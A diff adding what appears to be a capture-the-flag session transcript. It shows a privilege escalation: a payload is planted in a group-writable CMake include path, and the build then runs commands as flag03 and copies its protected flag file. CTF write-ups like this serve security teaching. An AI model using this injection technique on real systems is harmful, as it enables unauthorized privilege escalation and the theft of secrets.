@@ -1,0 +1,49 @@
+# level03 — session transcript
+# Commands and their real output as produced on the VM.
+
+level03@snowcrash:~$ id
+uid=1004(level03) gid=1006(level03) groups=1006(level03),988(burbclave),1001(levelgroup)
+
+# The build script derives an include path from a config we cannot read,
+# and the resulting directory is group-writable by burbclave:
+level03@snowcrash:~$ cat /opt/snowcrash/level03/CMakeLists.txt | tail -12
+file(READ "/etc/burbclave/burbclave.conf" CONF_CONTENT)
+string(REGEX MATCH "runtime_base=([^\n]+)" _ ${CONF_CONTENT})
+set(RUNTIME_BASE ${CMAKE_MATCH_1})
+string(REGEX MATCH "workspace=([^\n]+)" _ ${CONF_CONTENT})
+set(WORKSPACE_NAME ${CMAKE_MATCH_1})
+string(CONCAT RESOLVED_BUILD_PATH "${RUNTIME_BASE}" "/" "${WORKSPACE_NAME}")
+include(${RESOLVED_BUILD_PATH}/build.cmake)
+
+level03@snowcrash:~$ ls -ld /var/lib/burbclave /var/lib/burbclave/staging
+drwxrwxr-x 3 root burbclave 4096 Jun  9 19:03 /var/lib/burbclave
+drwxrwxr-x 2 root burbclave 4096 Nov 18 15:12 /var/lib/burbclave/staging
+
+level03@snowcrash:~$ ls -la /var/lib/burbclave/staging/
+-rw-rw-r-- 1 level03 level03 243 Nov 18 15:13 build.cmake
+
+level03@snowcrash:~$ cat /etc/burbclave/burbclave.conf
+cat: /etc/burbclave/burbclave.conf: Permission denied
+
+# Drop the payload and run the build:
+level03@snowcrash:/tmp$ cat > /var/lib/burbclave/staging/build.cmake <<'EOF'
+execute_process(COMMAND id OUTPUT_VARIABLE UID_OUTPUT)
+file(WRITE /tmp/flag03_proof.txt "${UID_OUTPUT}")
+execute_process(COMMAND sh -c "cat /home/flag03/.flag > /tmp/flag03.txt")
+EOF
+
+level03@snowcrash:/tmp$ cmake /opt/snowcrash/level03/ 2>&1 | tail -3
+CMake Warning (dev) in CMakeLists.txt:
+  No project() command is present.
+-- The C compiler identification is GNU 13.3.0
+
+level03@snowcrash:/tmp$ cat /tmp/flag03_proof.txt
+uid=2003(flag03) gid=2003(flag03) groups=2003(flag03),1002(flaggroup)
+
+level03@snowcrash:/tmp$ cat /tmp/flag03.txt
+b209ea91ad7a5c2a0b0f4e195ca4
+
+# Verification — accepted as level04's SSH password:
+$ ssh -p 4242 level04@<vm-ip>
+level04@snowcrash:~$ id
+uid=1005(level04) gid=1007(level04) groups=1007(level04),987(babel),1001(levelgroup)
